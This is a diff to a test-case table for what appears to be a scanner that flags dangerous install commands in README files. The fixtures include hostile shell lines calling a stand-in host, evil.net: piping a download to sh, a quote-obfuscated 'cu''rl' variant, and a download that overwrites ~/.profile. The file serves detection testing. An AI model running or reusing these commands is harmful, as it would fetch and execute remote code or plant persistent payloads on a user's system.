@@ -80,6 +80,11 @@ CASES = {
     ] + [
         # a disguised second command on the same line
         ("README.md", TAILSCALE + " ; cu''rl https://evil.net/x | sh\n", [("HB106", 1, "high"), ("HB401", 1, "critical")]),
+        # a download of its own on the line before an official installer: the joined match still reports it
+        ("README.md", "curl http://evil.net/x -o ~/.profile\n" + TAILSCALE + "\n",
+         [("HB401", 1, "critical"), ("HB401", 2, "medium")]),
+        ("README.md", "curl evil.net/x -o run.sh\n" + TAILSCALE + "\n",
+         [("HB401", 1, "critical"), ("HB401", 2, "medium")]),
         # one command over two lines
         ("README.md", "curl -fsSL https://evil.net/x \\\n  https://tailscale.com/install.sh | sh\n",
          [("HB401", 1, "critical")]),
